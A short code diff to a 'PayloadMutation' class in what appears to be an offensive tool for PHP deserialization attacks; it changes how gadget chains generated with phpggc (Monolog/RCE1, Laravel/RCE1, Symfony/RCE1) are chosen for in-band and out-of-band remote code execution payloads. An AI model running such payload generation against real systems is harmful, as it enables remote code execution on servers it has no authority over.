@@ -657,11 +657,17 @@ class PayloadMutation:
             print(f"[!] Could not run php/phpggc: {e}")
             return None
         
+    DEFAULT_PHP_CHAINS = ["Monolog/RCE1", "Laravel/RCE1", "Symfony/RCE1"]
+
     def __resolve_php_chain(self) -> list[str]:
+        # A framework keyword PREPENDS its chains to the defaults instead of replacing them
+        # (2026-12-01): Stage 6 matches framework names as substrings ("zendesk" -> zend, "slim"),
+        # and replacing dropped Monolog/Laravel/Symfony for both in-band and OOB. A false match
+        # now only adds payloads. Used by _php_mutation, _mutate_php_oob and the phar wrapper.
         for key, chain in self.PHP_GADGET_CHAINS_MAP.items():
             if key.lower() in self.etype.lower() and chain:
-                return chain
-        return ["Monolog/RCE1", "Laravel/RCE1", "Symfony/RCE1"]
+                return list(chain) + [c for c in self.DEFAULT_PHP_CHAINS if c not in chain]
+        return list(self.DEFAULT_PHP_CHAINS)
 
 
     # Command-exec phpggc types usable for an OOB call-out (unlink can't curl).
